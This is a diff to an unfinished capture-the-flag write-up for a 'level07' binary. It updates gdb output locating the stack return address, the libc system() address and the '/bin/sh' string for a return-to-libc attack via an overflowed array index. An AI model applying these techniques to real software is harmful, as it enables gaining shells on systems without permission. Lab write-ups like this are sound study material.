@@ -306,6 +306,10 @@ Stack level 0, frame at 0xffffd720:
 ```
 Our return address is `0xf7e45513`.
 Than we search for ur inputed value (128 or 0x00000080) at index 1. And known return address to know at which index it is saves
+
+We scan big chunk of stack.
+
+``` bash
 (gdb)  x/250wx $esp
 0xffffd530:	0xffffd554	0x00000014	0xf7fcfac0	0xf7fdc714
 0xffffd540:	0x00000098	0xffffffff	0xffffd80c	0xffffd7b8
@@ -385,7 +389,7 @@ The address of the `system()` function inside `libc` must be identified.
 With `gdb` we need to run
 
 ```bash
-gdb ./level2
+gdb ./level07
 ```
 
 and inside the debugger
@@ -398,7 +402,7 @@ and inside the debugger
 Address used:
 
 ```text
-0xb7e6b060
+0xf7e6aed0
 ```
 
 This function will execute shell commands.
@@ -426,36 +430,40 @@ and inside the debugger
 
 This returns something similar to:
 ```bash
-process 5919
+process 1644
 Mapped address spaces:
 
 	Start Addr   End Addr       Size     Offset objfile
-	 0x8048000  0x8049000     0x1000        0x0 /home/user/level2/level2
-	 0x8049000  0x804a000     0x1000        0x0 /home/user/level2/level2
-	0xb7e2b000 0xb7e2c000     0x1000        0x0 
-	0xb7e2c000 0xb7fcf000   0x1a3000        0x0 /lib/i386-linux-gnu/libc-2.15.so
-	0xb7fcf000 0xb7fd1000     0x2000   0x1a3000 /lib/i386-linux-gnu/libc-2.15.so
-	0xb7fd1000 0xb7fd2000     0x1000   0x1a5000 /lib/i386-linux-gnu/libc-2.15.so
-	0xb7fd2000 0xb7fd5000     0x3000        0x0 
-	0xb7fdb000 0xb7fdd000     0x2000        0x0 
-	0xb7fdd000 0xb7fde000     0x1000        0x0 [vdso]
-	0xb7fde000 0xb7ffe000    0x20000        0x0 /lib/i386-linux-gnu/ld-2.15.so
-	0xb7ffe000 0xb7fff000     0x1000    0x1f000 /lib/i386-linux-gnu/ld-2.15.so
-	0xb7fff000 0xb8000000     0x1000    0x20000 /lib/i386-linux-gnu/ld-2.15.so
-	0xbffdf000 0xc0000000    0x21000        0x0 [stack]
+	 0x8048000  0x8049000     0x1000        0x0 /home/users/level07/level07
+	 0x8049000  0x804a000     0x1000     0x1000 /home/users/level07/level07
+	 0x804a000  0x804b000     0x1000     0x2000 /home/users/level07/level07
+	0xf7e2b000 0xf7e2c000     0x1000        0x0 
+	0xf7e2c000 0xf7fcc000   0x1a0000        0x0 /lib32/libc-2.15.so
+	0xf7fcc000 0xf7fcd000     0x1000   0x1a0000 /lib32/libc-2.15.so
+	0xf7fcd000 0xf7fcf000     0x2000   0x1a0000 /lib32/libc-2.15.so
+	0xf7fcf000 0xf7fd0000     0x1000   0x1a2000 /lib32/libc-2.15.so
+	0xf7fd0000 0xf7fd4000     0x4000        0x0 
+	0xf7fd8000 0xf7fdb000     0x3000        0x0 
+	0xf7fdb000 0xf7fdc000     0x1000        0x0 [vdso]
+	0xf7fdc000 0xf7ffc000    0x20000        0x0 /lib32/ld-2.15.so
+	0xf7ffc000 0xf7ffd000     0x1000    0x1f000 /lib32/ld-2.15.so
+	0xf7ffd000 0xf7ffe000     0x1000    0x20000 /lib32/ld-2.15.so
+	0xfffdd000 0xffffe000    0x21000        0x0 [stack]
 ```
 
 To scan all libraries globally, start at the lowest library address `(0xb7e2c000)` and define a search range of `2000000 bytes` to ensure full coverage
 
 ```bash
-  find 0xb7e2c000, +2000000, "/bin/sh"
+  find 0xf7e2b000, +2000000, "/bin/sh"
 ```
 
 Address used:
 
 ```text
-0xb7f8cc58
+0xf7fd3b74
 ```
+
+#####COUNTINIOUE FROM HERE
 ## Sumaray
 
 So we want to write system() address at index 1073741824(114)
